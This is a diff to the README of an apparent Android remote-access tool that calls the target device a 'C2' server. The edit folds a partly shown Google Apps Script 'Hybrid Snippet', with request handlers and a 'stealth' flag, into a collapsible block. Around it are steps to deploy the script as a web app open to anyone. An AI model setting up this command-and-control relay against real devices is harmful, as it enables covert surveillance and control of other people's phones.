@@ -396,6 +396,9 @@ In **Direct IPv6 Mode**, the **target Android device itself acts as the C2 web s
 1. Create a **New** <a href="https://docs.google.com/spreadsheets/u/0/" target="_blank">Google Sheet</a>.
 2. Navigate to **Extensions** → **Apps Script** → **Paste in the Hybrid Snippet below:**
 
+<details>
+<summary><b>Click for Google Sheet Hybrid Snippet</b></summary>
+
 ```javascript
 function doGet(e) { return handleRequest(e); }
 function doPost(e) { return 
@@ -445,6 +448,9 @@ data.stealth === "true") ? "ACTIVE" : "OFF",
   }
 }
 ```
+
+</details>
+
 3. Click **Deploy** → **New Deployment** → **Web App** → **Execute as Me** *(E-Mail)* → **Who has Access: Anyone**.
 
 > [!IMPORTANT]
